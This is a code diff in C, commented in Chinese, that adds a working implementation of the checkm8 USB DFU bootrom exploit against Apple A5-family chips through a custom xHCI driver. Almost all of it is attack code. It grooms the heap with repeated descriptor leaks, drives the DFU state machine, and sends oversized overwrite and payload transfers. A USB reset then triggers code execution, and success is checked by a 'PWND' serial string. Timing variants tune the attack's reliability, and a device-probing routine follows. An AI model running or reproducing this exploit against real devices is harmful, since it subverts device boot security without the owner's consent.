+        unsigned long s2 = getenv("A5X_S2_WIN") ? strtoul(getenv("A5X_S2_WIN"), NULL, 10) : 12000;
+        int s2len = getenv("A5X_S2_LEN") ? atoi(getenv("A5X_S2_LEN")) : padding + 0x40;
+        cc = async_ctrl(0x21, 1, 0, 0, s2len, data, s2, &sent);
+        printf("  async wLen=0x%X cc=%lu sent=0x%lX（窗口 %luµs）\n", s2len, cc, sent, s2);
+    }
+
+    /* 大包之后、CLRSTATUS 之前读一次真实状态：
+       cc=1 说明含 STATUS 的整条 TD 成功完成，设备多半已经把这笔下载正常收尾、
+       推进到下一个 DFU 状态。参考实现不发 STATUS，设备停在中途 —— 两者的差别就
+       体现这个值上。 */
+    ZeroMemory(buf, sizeof(buf));
+    do_ctrl(0xA1, 3, 0, 0, 6, buf, &cc);
+    printf("  大包后状态=%u cc=%lu\n", buf[4], cc);
+    /* DFU_CLRSTATUS 只在设备处于 ERROR 状态时合法。
+       我们的流程走到这里设备是状态 5（DNLOAD-IDLE，正常下载中），
+       此时发 CLRSTATUS 属于非法请求，很可能就是后面一连串 cc=4 的起因。
+       ipwndfu 之所以在这里发，是因为它的大包只跑了 100µs 就取消，设备停在别处。
+       A5X_NO_CLR=1 可以跳过它对比。 */
+    if (!getenv("A5X_NO_CLR")) {
+        do_ctrl_out(0x21, 4, 0, 0, 0, NULL, &cc);
+        printf("  clr_status cc=%lu\n", cc);
+    } else {
+        printf("  跳过 clr_status\n");
+    }
+    Sleep(500);
+
+    /* ---- 阶段 3：堆占位 ---- */
+    printf("[3/4] stall + leak + overwrite + payload\n");
+    /* A5 的原始流程阶段 3 没有 stall（那是 ipwndfu 的 A6 路径）。
+       02/03 会让 EP0 进 halt，后面所有请求都会超时 —— 实测 stall cc=6 之后
+       紧接着 leak/overwrite/payload 全是 0xFFFF0020。 */
+    if (!getenv("A5X_NO_STALL")) {
+        do_ctrl_out(0x02, 3, 0, 0x80, 0, NULL, &cc);
+        printf("  stall cc=%lu\n", cc);
+    } else {
+        printf("  跳过 stall\n");
+    }
+    ZeroMemory(buf, sizeof(buf));
+    /* A5 阶段 3 用的是 no_leak（wLength=0x81），不是 leak（0x80）。 */
+    do_ctrl(0x80, 6, 0x0304, 0x040A, 0x81, buf, &cc);
+    printf("  no_leak cc=%lu\n", cc);
+
+    if (getenv("A5X_SUBMIT3")) {
+        /* checkm8 收尾三连：只提交、不等完成、不 Stop。
+           上一笔留在环上不结束，下一笔的 SETUP 到达时把它顶掉 —— 这才是
+           参考实现（AVR）的行为，设备侧被中断的 DFU 任务结构才会被改坏。 */
+        busy_us(350);
+        printf("  submit_leak(0x81)  cc=%lu\n", submit_ctrl(0x80, 6, 0x0304, 0x040A, 0x81, NULL, 0));
+
+        /* overwrite：0xCC 垫包 + 64B overwrite = 实际 128 > wLength 64 */
+        memset(data, 0xCC, 0x40);
+        memcpy(data + 0x40, g_a5_overwrite, 0x40);
+        busy_us(280);
+        printf("  submit_overwrite(128/64) cc=%lu\n", submit_ctrl(0x00, 0x00, 0, 0, 0x40, data, 0x80));
+
+        /* payload：0xCC 垫包 + 640B = 实际 704 > wLength 640 */
+        memset(data, 0xCC, 0x40);
+        memcpy(data + 0x40, payload, 640);
+        busy_us(600);
+        printf("  submit_payload(704/640)  cc=%lu\n", submit_ctrl(0x21, 1, 0, 0, 640, data, 704));
+    } else {
+    {
+        unsigned long s3 = 0, w3 = getenv("A5X_S3_WIN") ? strtoul(getenv("A5X_S3_WIN"), NULL, 10) : 5000;
+        int nopad = getenv("A5X_NO_PAD") != NULL;
+
+        if (nopad) {
+            /* A6 风格：wLength 与数据等长，完全合法，靠 UAF 而非溢出。
+               leak 释放掉的块由这一笔正好填进去。 */
+            g_asyncDataLen = 0;
+            g_asyncSetupDelay = 400;
+            cc = async_ctrl(0x00, 0x00, 0, 0, 0x40, g_a5_overwrite, w3, &s3);
+            g_asyncSetupDelay = 0;
+            printf("  overwrite(64/64) sent=%lu cc=%lu\n", s3, cc);
+
+            g_asyncSetupDelay = 1300;
+            cc = async_ctrl(0x21, 1, 0, 0, 640, payload, w3, &s3);
+            g_asyncSetupDelay = 0;
+            printf("  payload(640/640) sent=%lu cc=%lu\n", s3, cc);
+        } else {
+
+        /* overwrite：0x40 的 0xCC 垫包 + 64 字节 overwrite，实际发 128 > wLength=64 —— 溢出点 */
+        memset(data, 0xCC, 0x40);
+        memcpy(data + 0x40, g_a5_overwrite, 0x40);
+        g_asyncDataLen = 0x80;
+        g_asyncSetupDelay = 400;
+        cc = async_ctrl(0x00, 0x00, 0, 0, 0x40, data, w3, &s3);
+        g_asyncDataLen = 0;
+        g_asyncSetupDelay = 0;
+        printf("  overwrite(128B/64) sent=%lu cc=%lu\n", s3, cc);
+
+        /* payload：0x40 垫包 + 640 字节 payload，wLength=640 */
+        memset(data, 0xCC, 0x40);
+        memcpy(data + 0x40, payload, 640);
+        g_asyncDataLen = 704;
+        g_asyncSetupDelay = 1300;
+        cc = async_ctrl(0x21, 1, 0, 0, 640, data, w3, &s3);
+        g_asyncDataLen = 0;
+        g_asyncSetupDelay = 0;
+        printf("  payload(704B/640) sent=%lu cc=%lu\n", s3, cc);
+    }
+    }
+    }
+
+    /* ---- USB reset 触发执行 ---- */
+    printf("[4/4] USB reset 触发\n");
+    ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
+    Sleep(700);
+    read_serial(ser, sizeof(ser));
+    printf("  串号: %s\n", ser[0] ? ser : "(读不到)");
+    if (strstr(ser, "PWND:[")) { printf("  >>> OK: pwned <<<\n"); return 0; }
+    return 7;
+}
+
+static int a5x_pwn(unsigned long port)
+{
+    unsigned long die[2], cc = 0;
+    unsigned char buf[0x100];
+    unsigned char data[0x800];
+    char ser[256];
+    int i, ok;
+    const unsigned char *payload = g_a5_payload_8940;
+    int padding = g_a5_padding_8940;
+    const char *cpuname = "8940";
+
+    die[0] = port; die[1] = 0x103;
+    if (getenv("A5X_IPWNDFU")) return a5x_ipwndfu(port);
+
+    ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
+    Sleep(300);
+    read_serial(ser, sizeof(ser));
+    printf("  dev: %s\n", ser[0] ? ser : "(读不到)");
+    if (strstr(ser, "PWND:[")) { printf("  已经 pwned\n"); return 0; }
+
+    tlog_open();
+    tlog_mark("start");
+
+    /* A5X_SKIPRESET=1：传输结束后不 Reset EP，保留主机侧数据 toggle。
+       这是 Arduino 的行为 —— 它从不重置端点，而 Reset EP 会把主机 toggle 打回
+       DATA0，设备若还停在 DATA1 就会把后续包当重复包丢掉。 */
+    if (getenv("A5X_SKIPRESET")) {
+        unsigned long f = 1;
+        int rc = ioctl(IMAG_XHCI_SETFLAGS, &f, sizeof(f), NULL, 0, NULL);
+        printf("  SkipResetEp=%lu %s\n", f, rc == 0 ? "已开启" : "设置失败");
+    }
+
+    /* 预检 + 自愈：干净设备进 DFU 后停在 2(idle)。
+       上一轮失败会把它留在 5(dnload-idle) / 7(manifest) / 8(wait-reset)，
+       此时直接跑出来的数据全是废的。先试一次自愈（ZLP 收尾 → 端口复位），
+       还不回 2 就退出，别浪费一整轮。 */
+    {
+        int st0 = a7_dfu_state(), k;
+        printf("  起始状态=%d %s\n", st0, st0 == 2 ? "(干净)" : "(需要自愈)");
+        if (st0 != 2) {
+            unsigned long oldto = g_ctrl_to;
+            g_ctrl_to = 300;                               /* 自愈期间别等 1.5 秒 */
+            /* 先试端口复位（最快）；不行再 ZLP 收尾 + 再复位 */
+            ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
+            Sleep(400);
+            st0 = a7_dfu_state();
+            if (st0 != 2) {
+                do_ctrl_out(0x21, 1, 0, 0, 0, NULL, &cc);  /* 零长度收尾 → manifest */
+                Sleep(300);
+                for (k = 0; k < 4; k++) {
+                    st0 = a7_dfu_state();
+                    if (st0 == 8 || st0 == 2) break;
+                    Sleep(80);
+                }
+                if (st0 != 2) {
+                    ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
+                    Sleep(400);
+                    st0 = a7_dfu_state();
+                }
+            }
+            g_ctrl_to = oldto;
+            printf("  自愈后状态=%d\n", st0);
+            if (st0 != 2) {
+                printf("  ✗ 自愈失败，请重新进 DFU 再跑（本轮直接退出）\n");
+                return 5;
+            }
+        }
+    }
+
+    /* A5X_BARE=1：裸模式（BSR=1），设备不出地址，和 Arduino 的 addr=0 一致。
+       这种模式插槽停在 Default，STALL 之后只能用 rebuild 救，不能用 Reset EP。 */
+    if (getenv("A5X_BARE")) {
+        unsigned long v = 1;
+        int r = ioctl(IMAG_XHCI_SETBSR, &v, sizeof(v), NULL, 0, NULL);
+        printf("  BSR=1（裸模式）rc=%d\n", r);
+    }
+
+    /* 自愈（端口复位）之前读的串号可能为空 —— 复位后设备才稳定。
+       重读一次；这次读到 8942 就不会误用 8940 的 payload/padding。 */
+    if (!ser[0] || !strstr(ser, "CPID:")) {
+        read_serial(ser, sizeof(ser));
+        printf("  自愈后重读 dev: %s\n", ser[0] ? ser : "(仍读不到)");
+    }
+
+    /* 按 CPID 选 payload / padding（与 constants.h 一致） */
+    if (strstr(ser, "8942"))      { payload = g_a5_payload_8942; padding = g_a5_padding_8942; cpuname = "8942"; }
+    else if (strstr(ser, "8945")) { payload = g_a5_payload_8945; padding = g_a5_padding_8945; cpuname = "8945"; }
+    else if (strstr(ser, "8940")) { cpuname = "8940"; }
+    if (getenv("A5X_FORCE_8942")) {
+        payload = g_a5_payload_8942; padding = g_a5_padding_8942; cpuname = "8942(forced)";
+    }
+    printf("  芯片 %s，padding=0x%X\n", cpuname, padding);
+
+    /* ---------------- 阶段 1：heap feng-shui ---------------- */
+    tlog_mark("A5-1");
+    printf("[1/3] stall + 620 次泄漏\n");
+    if (getenv("A5X_NOSTALL")) {
+        printf("      跳过 stall(02/03)\n");
+    } else {
+        do_ctrl_out(0x02, 3, 0, 0x80, 0, NULL, &cc);
+        printf("      stall(02/03) cc=%lu\n", cc);
+        if (getenv("A5X_REBUILD")) {
+            /* STALL 之后 EP0 停在 Halted，Default 状态的插槽不接受 Reset EP /
+               Set TR Deq，硬件就不再消费 EP0 环 —— 表现是此后全部无事件超时。
+               唯一可靠的办法是把插槽拆了重建；裸模式下设备侧看不到任何变化。 */
+            unsigned long d6[2] = { 0, 0 };
+            int r = ioctl(IMAG_XHCI_REBUILD, NULL, 0, d6, sizeof(d6), NULL);
+            printf("      rebuild rc=%d slot=%lu st=%lu\n", r, d6[0], d6[1]);
+            Sleep(200);
+        } else if (getenv("A5X_RESET_AFTER_STALL")) {
+            /* stall 已经把 EP0 打死；端口复位能救活它，而 SRAM（堆）不受影响。
+               这是"既要 stall 的堆效果、又不想被 halt 卡住"的中间路线。 */
+            tlog_mark("reset-after-stall");
+            ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
+            Sleep(400);
+            printf("      复位后状态=%d\n", a7_dfu_state());
+        }
+    }
+    ok = 0;
+    if (getenv("A5X_NO_LEAK")) {
+        printf("      [SKIP] 跳过 620 次泄漏（二分用）\n");
+    } else {
+    {
+        /* 参考实现的 IN 全是 NAK：泄漏的作用是"SED 触发分配"，不是读到数据。
+           Arduino 发完 SETUP 打一个 IN token，NAK 就走；我们用短超时模拟，
+           并且**不因失败中断**——620 次必须发满。 */
+        unsigned long oldto = g_ctrl_to;
+        int n1 = 0;
+        const char *ge = getenv("A5X_LEAK_GAP");
+        unsigned long gap = ge ? strtoul(ge, NULL, 0) : 0;
+        g_ctrl_to = 20;
+        if (gap) {
+            /* 复现 Arduino 的 SETUP→IN 间隙（参考 trace 里是 ~12ms）。
+               用异步原语：SETUP 开门铃 → 等 gap → 推 IN → 再等一会儿收结果。 */
+            printf("      泄漏用异步，SETUP→IN 间隙 %luµs\n", gap);
+            g_asyncSetupDelay = gap;
+            /* 注意：不能把 IN 长度改成 64 去"只读一包"（2026-12-13 实测）。
+               SETUP 声明 wLength=0x80 却只读 64，设备侧会留一个未完成的数据阶段，
+               紧接着的 no_leak 就报 cc=0xFFFF0020，整轮作废。
+               AVR 能这么干是因为它逐包手动控制，xHCI 的 TD 必须走完整。 */
+            for (i = 0; i < 620; i++) {
+                unsigned long sent = 0;
+                cc = 0;
+                async_ctrl(0x80, 6, 0x0304, 0x040A, 0x80, NULL, 1500, &sent);
+                if (cc == 1) { ok++; n1++; }
+                if ((i % 200) == 199) printf("      %d/620（其中有数据 %d）\n", i + 1, n1);
+            }
+            g_asyncSetupDelay = 0;
+        } else {
+            for (i = 0; i < 620; i++) {
+                ZeroMemory(buf, sizeof(buf));
+                do_ctrl(0x80, 6, 0x0304, 0x040A, 0x80, buf, &cc);
+                if (cc == 1) { ok++; n1++; }
+                if ((i % 200) == 199) printf("      %d/620（其中有数据 %d）\n", i + 1, n1);
+            }
+        }
+        g_ctrl_to = oldto;
+    }
+    }
+    if (!getenv("A5X_NO_LEAK"))
+        printf("      泄漏完成：发满 620 次，收到数据 %d 次\n", ok);
+    ZeroMemory(buf, sizeof(buf));
+    do_ctrl(0x80, 6, 0x0304, 0x040A, 0x81, buf, &cc);
+    printf("      no_leak cc=%lu\n", cc);
+
+    /* 这是整轮唯一可信的"EP0 是否健康"判据。
+       自愈后 GET_STATUS 说 2 也可能是假象（实测：状态看着是 2，
+       但 21/01 立刻 cc=4 STALL，泄漏完 no_leak=4）。
+       真干净的设备这里一定是 cc=1；不健康就别往下跑，白费阶段 2/3。 */
+    if (cc != 1) {
+        printf("      ✗ EP0 不健康（no_leak cc=%lu，期望 1）—— 本轮作废\n", cc);
+        printf("      请把设备断电重启，重新手动进 DFU 后再跑。\n");
+        return 6;
+    }
+
+    /* ---------------- 阶段 2：set global state ---------------- */
+    tlog_mark("A5-2");
+    printf("[2/3] set global state\n");
+    ZeroMemory(data, sizeof(data));
+    memset(data, 0xCC, 0x80);
+    cc = 0;
+    do_ctrl_out_ex(0x21, 1, 0, 0, 0x40, data, 0x80, 1500, &cc);
+    printf("      21/01 w=0x40 发2包 cc=%lu  状态=%d\n", cc, a7_dfu_state());
+
+    if (getenv("A5X_BIG_FIRST")) {
+        /* 在 ZLP 之前（设备还在状态 5）把那一笔大 DNLOAD 发完。
+           此时设备把它当正常下载收下，不会挂死；堆分配的效果一样。 */
+        cc = 0;
+        do_ctrl_out_ex(0x21, 1, 0, 0, padding + 0x40, data, padding + 0x40, 2000, &cc);
+        printf("      [BIG-FIRST] 21/01 w=0x%X 26包 cc=%lu  状态=%d\n",
+               padding + 0x40, cc, a7_dfu_state());
+    }
+
+    cc = 0;
+    do_ctrl_out(0x21, 1, 0, 0, 0, NULL, &cc);
+    if (!getenv("A5X_FAST3") && !getenv("A5X_FAST_BIG_ASYNC")) {
+        printf("      ZLP cc=%lu  状态=%d（期望 7）\n", cc, a7_dfu_state());
+    }
+
+    if (getenv("A5X_FAST_BIG_ASYNC")) {
+        /* 参考实现的顺序是：ZLP → GET_STATUS #1 → GET_STATUS #2 → 大包 SETUP。
+           我们之前把这两次读放在大包【之后】，顺序反了。
+           这里只用 do_ctrl 读两次、状态值直接取响应第 5 字节（st[4]），
+           不再调 a7_dfu_state()——那个函数自己会多发一次 GET_STATUS。 */
+        if (!getenv("A5X_NO_PRE_GS")) {
+            /* 读几次可配：状态是随时间从 5→6→7 推进的，读得越多越靠后。
+               实测状态 7 时大包发不出去（cc=27/sent=0），状态 6 时能发，
+               所以这个次数直接决定大包成败。 */
+            int gsn = getenv("A5X_GS_COUNT") ? atoi(getenv("A5X_GS_COUNT")) : 2;
+            int gi;
+            for (gi = 0; gi < gsn; gi++) {
+                ZeroMemory(buf, sizeof(buf));
+                do_ctrl(0xA1, 3, 0, 0, 6, buf, &cc);
+                printf("      get status #%d（大包前）cc=%lu 状态=%u\n", gi + 1, cc, buf[4]);
+            }
+        }
+
+        /* 抓包：GET_STATUS #2 → 大包 SETUP 之间还有 1304µs */
+        busy_us(1300);
+
+        unsigned long sent = 0;
+        /* 发送窗口：参考抓包里 26 个 64B 包每包间隔 ~1ms，合计 ~26ms。
+           窗口给短了，Stop Endpoint 会在硬件发完之前把它掐掉 —— 表现就是
+           cc=27(Stopped-Length-Invalid) 且 sent=0，一个字节都没上线。 */
+        unsigned long win = getenv("A5X_BIG_WINDOW") ? strtoul(getenv("A5X_BIG_WINDOW"), NULL, 10) : 5000;
+
+        if (getenv("A5X_A6STYLE")) {
+            /* ---- 照 A6 g_setup()（唯一稳定 pwn 的那条路径）----
+               A6 要的不是"发满"，而是【发不满】：
+                 发 wLength → 若 sent < padding → 用 00/00 补到 padding
+                 → 补发必须 STALL(cc=6)，那才是命中溢出点；发满了就算失败、重试。
+               我们之前一直加长窗口让它发满，方向正好相反。 */
+            int k6, hit6 = 0;
+            unsigned long tmo6 = getenv("A5X_A6_TMO") ? strtoul(getenv("A5X_A6_TMO"), NULL, 10) : 4000;
+            for (k6 = 0; k6 < 20 && !hit6; k6++) {
+                unsigned long s6 = 0, c6 = 0;
+                cc = async_ctrl(0x21, 1, 0, 0, padding + 0x40, data, tmo6, &s6);
+                printf("      [A6] #%d w=0x%X sent=0x%lX cc=%lu\n", k6 + 1, padding + 0x40, s6, cc);
+                if (s6 < (unsigned long)padding) {
+                    memset(data, 0x41, (size_t)(padding - s6));
+                    do_ctrl_out(0x00, 0x00, 0, 0, (int)(padding - s6), data, &c6);
+                    printf("      [A6] push %lu cc=%lu%s\n", padding - s6, c6,
+                           c6 == 6 ? "  ← 命中 STALL！" : "");
+                    if (c6 == 6) { hit6 = 1; break; }
+                }
+                do_ctrl_out(0x21, 1, 0, 0, 0x40, data, &c6);   /* 收尾，进入下一轮 */
+                Sleep(5);
+            }
+            printf("      [A6] 结果: %s\n", hit6 ? "命中" : "未命中");
+            sent = hit6 ? (unsigned long)padding : 0;
+        } else if (getenv("A5X_PARTIAL")) {
+            /* ---- 让数据阶段【发不满】----
+               参考实现发完 26 包就不管 status，传输停在"未完成"，
+               随后 USB reset 把缓冲释放掉、而 global state 仍指着它 → UAF。
+               xHCI 的 TD 一旦完整执行就会正常收尾，所以这里故意少发几包：
+               数据阶段永远不结束 → STATUS 不会执行 → 传输保持未完成。
+               然后端口复位，等价于参考的 USB reset。 */
+            unsigned long npk = getenv("A5X_PARTIAL_PKTS") ? strtoul(getenv("A5X_PARTIAL_PKTS"), NULL, 10) : 20;
+            unsigned long dlen = npk * 64;
+            unsigned long s6 = 0, c6 = 0;
+
+            g_asyncDataLen = (unsigned short)dlen;
+            cc = async_ctrl(0x21, 1, 0, 0, padding + 0x40, data, win, &s6);
+            g_asyncDataLen = 0;
+            printf("      [PART] 发%lu包=%luB / wLength=%lu  sent=0x%lX cc=%lu\n",
+                   npk, dlen, (unsigned long)(padding + 0x40), s6, cc);
+
+            ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, &c6);
+            Sleep(300);
+            printf("      [PART] 端口复位完成（模拟 USB reset）\n");
+            sent = s6;
+        } else {
+            /* 抓包实测：SETUP(wLength=1664) → 第一包之间有 1304µs，之后每包 ~1.1ms。
+               我们原来 setupDelayUs=0，SETUP 和数据同时推；设备来不及为 1664 字节
+               分配接收缓冲，包就被丢掉。这个间隙按抓包对齐。 */
+            unsigned long sd = getenv("A5X_BIG_SETUP_GAP") ? strtoul(getenv("A5X_BIG_SETUP_GAP"), NULL, 10) : 1300;
+            g_asyncSetupDelay = sd;
+            cc = async_ctrl(0x21, 1, 0, 0, padding + 0x40, data, win, &sent);
+            g_asyncSetupDelay = 0;
+        }
+        printf("      [FAST-ASYNC] 21/01 w=0x%X 发%d包 cc=%lu sent=0x%lX\n",
+               padding + 0x40, (padding + 0x40) / 0x40, cc, sent);
+    } else if (getenv("A5X_FAST3")) {
+        /* 极速路径：ZLP 之后不做任何状态读取、不打印，直接进阶段 3，
+           抢 7→8 那几毫秒的窗口。 */
+    } else if (getenv("A5X_FAST_BIG")) {
+        /* 状态 7 的窗口只有几毫秒（manifest 一完成就滑到 8，之后新 DNLOAD 会被拒）。
+           这里不做任何状态读取、不打印，紧贴 ZLP 直接把那一笔发出去。
+           用同步路径：如果设备在 manifest 里拒绝它，我们会拿到超时——正是想要的
+           "数据发出去了但传输没完成"。 */
+        cc = 0;
+        do_ctrl_out_ex(0x21, 1, 0, 0, padding + 0x40, data, padding + 0x40, 150, &cc);
+        printf("      [FAST] 21/01 w=0x%X 紧贴 ZLP 发出 cc=%lu  之后状态=%d\n",
+               padding + 0x40, cc, a7_dfu_state());
+    }
+
+    /* 注意：a7_dfu_state() 和上面这笔 do_ctrl 各自都会发一次 GET_STATUS。
+       状态 7 的窗口极短，在 FAST_BIG_ASYNC 路径下连一次都不能读，否则立刻滑到 8。 */
+    if (!getenv("A5X_SKIP_GS") && !getenv("A5X_FAST3") && !getenv("A5X_FAST_BIG_ASYNC")) {
+        ZeroMemory(buf, sizeof(buf));
+        do_ctrl(0xA1, 3, 0, 0, 6, buf, &cc);
+        printf("      get status #1 cc=%lu  状态=%d\n", cc, a7_dfu_state());
+        ZeroMemory(buf, sizeof(buf));
+        do_ctrl(0xA1, 3, 0, 0, 6, buf, &cc);
+        printf("      get status #2 cc=%lu  状态=%d\n", cc, a7_dfu_state());
+    } else if (!getenv("A5X_FAST_BIG_ASYNC")) {
+        printf("      跳过 get status x2  状态=%d\n", a7_dfu_state());
+    }
+
+    ZeroMemory(data, sizeof(data));
+    {
+        /* 这一笔必须"发完不等"：Arduino 的 send_out 只发包、不发状态阶段，
+           所以设备侧这个 DNLOAD 永远没完成，状态留在 manifest(7)。
+           我们如果补上状态阶段，设备会认为传输完成 → 掉回 5(dnload-idle)，
+           阶段3 的堆状态就全错了（实测：状态 5 vs 参考 7）。
+           wLength 与数据长度相等，不涉及溢出拆分，异步路径可用。 */
+        if (getenv("A5X_BIG_FIRST")) {
+            /* 已经在 ZLP 之前发过了 */
+        } else if (getenv("A5X_FAST_BIG_ASYNC")) {
+            /* 已经在 ZLP 之后立刻异步发过了 */
+        } else if (getenv("A5X_FAST_BIG")) {
+            /* 已经在 ZLP 之后立刻发过了 */
+        } else if (getenv("A5X_SKIP_BIG")) {
+            printf("      跳过 0x%X 这笔（它会把设备挂死）\n", padding + 0x40);
+        } else if (getenv("A5X_RESET_AFTER_BIG")) {
+            /* 发完立刻端口复位：设备那边还在等状态阶段，复位能把 EP0 救活，
+               同时 SRAM（堆）不受影响 —— 用来验证"数据落没落、状态保不保得住 7"。 */
+            unsigned long sent = 0;
+            cc = async_ctrl(0x21, 1, 0, 0, padding + 0x40, data, 60000, &sent);
+            tlog_mark("reset-after-big");
+            ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
+            Sleep(400);
+            printf("      21/01 w=0x%X 异步发%d包 cc=%lu sent=0x%lX → 复位后状态=%d（期望 7）\n",
+                   padding + 0x40, (padding + 0x40) / 0x40, cc, sent, a7_dfu_state());
+        } else if (getenv("A5X_BIG_SYNC")) {
+            cc = 0;
+            do_ctrl_out_ex(0x21, 1, 0, 0, padding + 0x40, data, padding + 0x40, 200, &cc);
+            printf("      21/01 w=0x%X 同步发%d包 cc=%lu  状态=%d（期望 7）\n",
+                   padding + 0x40, (padding + 0x40) / 0x40, cc, a7_dfu_state());
+        } else {
+            unsigned long sent = 0;
+            cc = async_ctrl(0x21, 1, 0, 0, padding + 0x40, data, 60000, &sent);
+            printf("      21/01 w=0x%X 异步发%d包 cc=%lu sent=0x%lX  状态=%d（期望 7）\n",
+                   padding + 0x40, (padding + 0x40) / 0x40, cc, sent, a7_dfu_state());
+        }
+    }
+
+    /* ---------------- 阶段 3：heap occupation ---------------- */
+    tlog_mark("A5-3");
+    printf("[3/3] heap occupation\n");
+    /* 参考实现会打印 "DFU state before stage3 = 7"——状态 7 = dfuMANIFEST-SYNC。
+       这是阶段 2 是否把设备带对了地方的硬指标，我们直接对比。 */
+    if (!getenv("A5X_FAST3") && !getenv("A5X_FAST_BIG_ASYNC")) {
+        printf("      >>> 进入阶段3前状态 = %d  （参考是 7）\n", a7_dfu_state());
+    }
+    if (getenv("A5X_STAGE3_ASYNC")) {
+        /* 用异步路径发阶段 3 的两笔溢出包 —— 目的是拿到 sent（同步路径看不到）。
+           wLength 仍是 0x40 / 640，实发 0x80 / 704：0xCC 垫包 + 真数据，
+           跟抓包里看到的一致（每笔多出一包 = 溢出 64 字节）。 */
+        unsigned long sent2 = 0;
+        unsigned long win2 = getenv("A5X_S3_WINDOW") ? strtoul(getenv("A5X_S3_WINDOW"), NULL, 10) : 20000;
+
+        ZeroMemory(buf, sizeof(buf));
+        do_ctrl(0x80, 6, 0x0304, 0x040A, 0x81, buf, &cc);
+        printf("      no_leak(前置) cc=%lu\n", cc);
+
+        memset(data, 0xCC, 0x40);
+        memcpy(data + 0x40, g_a5_overwrite, 0x40);
+        g_asyncDataLen = 0x80;
+        g_asyncSetupDelay = 400;          /* 抓包：overwrite 的 SETUP→第一包 424µs */
+        cc = async_ctrl(0x00, 0x00, 0, 0, 0x40, data, win2, &sent2);
+        g_asyncDataLen = 0;
+        g_asyncSetupDelay = 0;
+        printf("      overwrite(128B/64) sent=%lu cc=%lu\n", sent2, cc);
+
+        memset(data, 0xCC, 0x40);
+        memcpy(data + 0x40, payload, 640);
+        g_asyncDataLen = 704;
+        g_asyncSetupDelay = 1300;         /* 抓包：payload 的 SETUP→第一包 1324µs */
+        cc = async_ctrl(0x21, 1, 0, 0, 640, data, win2, &sent2);
+        g_asyncDataLen = 0;
+        g_asyncSetupDelay = 0;
+        printf("      payload(704B/640)  sent=%lu cc=%lu\n", sent2, cc);
+    } else if (getenv("A5X_SUBMIT3")) {
+        /* ---- checkm8 收尾三连：全部 submit ----
+           只提交 SETUP(+DATA)，不等完成、不发 Stop EP、不复位端点。
+           每一笔都留在 EP0 环上不完成；下一笔的 SETUP 到达设备时把上一笔顶掉，
+           设备侧被打断的那个 DFU 任务结构才会被改坏。
+           时序对齐参考实现：350µs / 280µs / 600µs。 */
+        busy_us(350);
+        cc = submit_ctrl(0x80, 6, 0x0304, 0x040A, 0x81, NULL, 0);
+        printf("      submit_leak(0x81)  cc=%lu\n", cc);
+
+        busy_us(280);
+        cc = submit_ctrl(0x00, 0x00, 0, 0, 0x40, g_a5_overwrite, 0);
+        printf("      submit_overwrite   cc=%lu\n", cc);
+
+        busy_us(600);
+        cc = submit_ctrl(0x21, 1, 0, 0, 640, payload, 0);
+        printf("      submit_payload     cc=%lu\n", cc);
+    } else {
+        ZeroMemory(buf, sizeof(buf));
+        do_ctrl(0x80, 6, 0x0304, 0x040A, 0x81, buf, &cc);
+        printf("      no_leak(前置) cc=%lu\n", cc);
+
+    /* overwrite：00/00，wLength=0x40，先垫 0xCC 再发真数据 */
+    /* Arduino 的 send_out 只等包被 ACK，不等状态阶段。
+       00/00 这种非法请求设备永远不会给状态阶段，所以我们也不能等 —— 用异步发。 */
+    memset(data, 0xCC, 0x40);
+    memcpy(data + 0x40, g_a5_overwrite, 0x40);
+    {
+        /* 必须走同步路径：只有它会把 dataLen>wLength 拆成 [wLength][64][64]... 多个 TRB。
+           异步路径单个 TRB 超长会被硬件判 cc=27（Length Invalid）。
+           超时压到 30ms —— 两个包早就发出去了，只是不等那个永远不会来的状态阶段。 */
+        cc = 0;
+        do_ctrl_out_ex(0x00, 0x00, 0, 0, 0x40, data, 0x80, 30, &cc);
+        printf("      overwrite(00/00, 128B/64) cc=%lu\n", cc);
+    }
+
+    /* payload：21/01，wLength=640，先垫 0xCC 再发 640 字节（同样不等状态阶段） */
+    memset(data, 0xCC, 0x40);
+    memcpy(data + 0x40, payload, 640);
+    {
+        cc = 0;
+        do_ctrl_out_ex(0x21, 1, 0, 0, 640, data, 640 + 0x40, 2000, &cc);
+        printf("      payload(704B/640) cc=%lu\n", cc);
+    }
+    }
+
+    Sleep(200);
     ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
     Sleep(500);
     ZeroMemory(ser, sizeof(ser));
@@ -1208,6 +2664,128 @@ static int a7x2_pwn(unsigned long port)
     printf("  之后串号: %s\n", ser[0] ? ser : "(读不到)");
     if (strstr(ser, "PWND:[")) { printf("  >>> OK: pwned <<<\n"); return 0; }
     return 7;
+}
+
+/* ============ A5 stall 之后的状态探测 ============
+   背景：stall(02/03) 之后，
+         02/03（纯 SETUP）  → cc=6 STALL   ← 设备还在回应
+         21/01（纯 SETUP）  → cc=4 无响应
+         GET_STATUS（有数据）→ cc=4 无响应
+   说明设备没死，只是对某些请求的处置变了。这条命令把组合逐条试一遍，
+   每试一条就用 02/03 复查一次存活，一旦不应答立刻停。
+
+   用法：xtest a5probe <port> */
+
+static int a5probe_run(unsigned long port)
+{
+    unsigned long die[2], cc = 0;
+    unsigned char buf[0x200];
+    char ser[256];
+    int alive = 1;
+
+    /* 默认走寻址模式：裸模式(BSR=1)的插槽停在 Default，STALL 之后
+       Reset Endpoint 会被拒，恢复不了。要裸模式请设 A5SP_BARE。 */
+    {
+        unsigned long bsr = getenv("A5SP_BARE") ? 1 : 0;
+        ioctl(IMAG_XHCI_SETBSR, &bsr, sizeof(bsr), NULL, 0, NULL);
+        printf("BSR=%lu (%s)\n", bsr, bsr ? "裸模式" : "寻址模式");
+    }
+
+    die[0] = port; die[1] = 0x103;
+    ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
+    Sleep(300);
+    read_serial(ser, sizeof(ser));
+    printf("dev: %s\n", ser[0] ? ser : "(读不到)");
+
+    printf("\n[0] 基准：stall 之前的状态\n");
+    ZeroMemory(buf, sizeof(buf));
+    do_ctrl(0xA1, 3, 0, 0, 6, buf, &cc);
+    printf("    GET_STATUS        cc=%lu  state=%d\n", cc, (int)buf[4]);
+
